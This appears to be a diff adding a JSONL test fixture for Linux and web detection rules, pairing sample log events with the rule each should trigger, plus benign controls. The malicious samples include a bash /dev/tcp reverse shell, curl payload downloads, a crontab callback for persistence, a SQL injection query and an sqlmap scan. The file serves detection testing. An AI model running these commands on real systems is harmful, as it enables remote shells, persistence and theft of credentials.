@@ -1,0 +1,10 @@
+{"_label": "malware rodando de /tmp", "_expected": ["lnx_process_from_temp_dir.yml"], "Image": "/tmp/.cache/update", "CommandLine": "/tmp/.cache/update --daemon"}
+{"_label": "reverse shell bash", "_expected": ["lnx_reverse_shell_dev_tcp.yml"], "Image": "/bin/bash", "CommandLine": "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1"}
+{"_label": "curl baixando script", "_expected": ["lnx_download_and_execute.yml"], "Image": "/usr/bin/curl", "CommandLine": "curl http://198.51.100.9/payload.sh"}
+{"_label": "cron com callback", "_expected": ["lnx_cron_persistence.yml"], "Image": "/bin/sh", "CommandLine": "echo '* * * * * curl http://198.51.100.9/x' >> /etc/crontab"}
+{"_label": "sqli na URL", "_expected": ["web_sql_injection_attempt.yml"], "cs-uri-query": "id=1 union select user,password from users", "cs-user-agent": "Mozilla/5.0"}
+{"_label": "sqlmap varrendo", "_expected": ["web_scanner_user_agent.yml"], "cs-uri-query": "id=1", "cs-user-agent": "sqlmap/1.7"}
+{"_label": "uso normal: editor", "_expected": [], "Image": "/usr/bin/code", "CommandLine": "code /home/rafael/projeto"}
+{"_label": "uso normal: navegador", "_expected": [], "cs-uri-query": "q=receita+de+bolo", "cs-user-agent": "Mozilla/5.0 (X11; Linux x86_64)"}
+{"_label": "uso normal: apt update", "_expected": [], "Image": "/usr/bin/apt", "CommandLine": "apt update"}
+{"_label": "uso normal: processo do sistema", "_expected": [], "Image": "/usr/sbin/sshd", "CommandLine": "sshd: rafael [priv]"}
